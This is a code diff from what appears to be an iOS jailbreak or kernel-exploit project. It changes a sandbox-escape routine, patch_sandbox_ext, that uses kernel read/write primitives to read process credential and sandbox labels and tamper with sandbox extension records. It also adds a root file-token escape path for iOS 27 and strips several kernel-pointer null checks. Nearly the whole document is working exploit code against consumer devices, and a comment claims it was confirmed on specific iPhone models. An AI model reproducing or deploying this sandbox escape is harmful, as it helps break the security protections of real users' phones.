@@ -11,11 +11,12 @@
 
 #import "sandbox.h"
 #import "../kexploit/kexploit_opa334.h"
+#import "../kexploit/terminus_backend.h"
+#import "../kexploit/terminus_sbx.h"
 #import "../kexploit/krw.h"
 #import "../kexploit/kutils.h"
 #import "../kexploit/vnode.h"
 #import "../kexploit/offsets.h"
-#import "../kexploit/terminus_bridge.h"
 #import "../research/sandbox_research.h"
 #import "../kexploit/kexploit_opa334.h"
 
@@ -25,29 +26,20 @@
 // This is almost same behavior with sandbox_extension_consume with r/w on root
 // Confirmed works on iPhone 14 Pro/17.2.1, iPhone SE3/26.0
 int patch_sandbox_ext(void) {
-    // iOS 27 (Terminus): the signed-token escape is the supported path here
-    // (one zeroed qword, no class-node rewrite; see sandbox_terminus_escape).
-    // Cached tokens for this boot cost no kernel work at all.
-    if (terminus_is_supported_ios27()) {
-        if (sandbox_terminus_consume_cached()) return 0;
-        if (sandbox_terminus_escape() == 0) return 0;
-        printf("[SANDBOX] Terminus: token escape failed; falling back to the legacy patch\n");
-    }
-    uint64_t self = proc_self();
-    if (!self) {
-        printf("[SANDBOX] patch_sandbox_ext skipped: proc_self unavailable (no kernel proc anchor)\n");
+    // On iOS 27 (Terminus), issue and consume real root file tokens instead
+    // of rewriting an extension record's class/path string in place. Never
+    // fall back to the in-place rewrite on a Terminus target: it writes 0x20
+    // zone windows over small, MTE-tagged extension objects.
+    if (terminus_backend_target_supported()) {
+        NSString *error = nil;
+        if (terminus_sbx_escape(&error)) return 0;
+        printf("[SANDBOX] Terminus root token escape failed: %s\n",
+               error.UTF8String ?: "unknown error");
         return -1;
     }
-    uint64_t label = proc_get_cred_label(self);
-    if (!label) {
-        printf("[SANDBOX] patch_sandbox_ext: no cred label for proc=%#llx\n", self);
-        return -1;
-    }
+
+    uint64_t label = proc_get_cred_label(proc_self());
     uint64_t sbx = label_get_sandbox(label);
-    if (!sbx) {
-        printf("[SANDBOX] patch_sandbox_ext: no sandbox label (label=%#llx)\n", label);
-        return -1;
-    }
     struct sandbox_label sbx_lbl = {0};
     kreadbuf(sbx, &sbx_lbl, sizeof(struct sandbox_label));
     uint64_t ext_set_kptr = (uint64_t)sbx_lbl.extension_set;
